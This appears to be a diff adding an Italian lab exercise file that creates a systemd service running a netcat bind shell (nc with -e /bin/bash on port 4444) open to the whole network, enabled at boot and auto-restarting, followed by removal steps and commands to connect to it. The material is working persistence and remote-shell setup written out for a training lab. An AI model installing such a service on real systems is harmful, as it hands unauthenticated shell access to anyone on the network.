@@ -1,0 +1,40 @@
+Es5 - Creare uno unit file di Systemd per permettere una shell aperta a tutti sulla rete (netcat in modalità listen con il processo /bin/bash) e provare a connettersi dalla propria macchina usando netcat
+
+# Installa netcat con supporto a -e (da root)
+apt update && apt install -y netcat-traditional
+
+# Crea lo unit file
+cat << 'EOF' > /etc/systemd/system/bindshell.service
+[Unit]
+Description=Bind Shell Netcat Lab
+After=network.target
+
+[Service]
+Type=simple
+ExecStart=/usr/bin/nc.traditional -lvnp 4444 -e /bin/bash
+Restart=always
+RestartSec=2
+
+[Install]
+WantedBy=multi-user.target
+EOF
+
+# Avvia, abilita e verifica porta in ascolto
+systemctl daemon-reload
+systemctl enable --now bindshell.service
+systemctl status bindshell.service --no-pager
+ss -tulpn | grep 4444
+
+# Rimozione completa del servizio
+systemctl disable --now bindshell.service
+rm -f /etc/systemd/system/bindshell.service
+systemctl daemon-reload
+
+-----------------------------------------------------------------
+# Per testare connessione remota:
+# Connessione diretta (Linux / macOS / Port Forwarding locale)
+nc -nv 127.0.0.1 4444
+
+# Da WSL verso host Windows (con IP host 0.0.0.0 su VirtualBox)
+WIN_IP=$(ip route show | awk '/default/ {print $3}')
+nc -nv "$WIN_IP" 4444
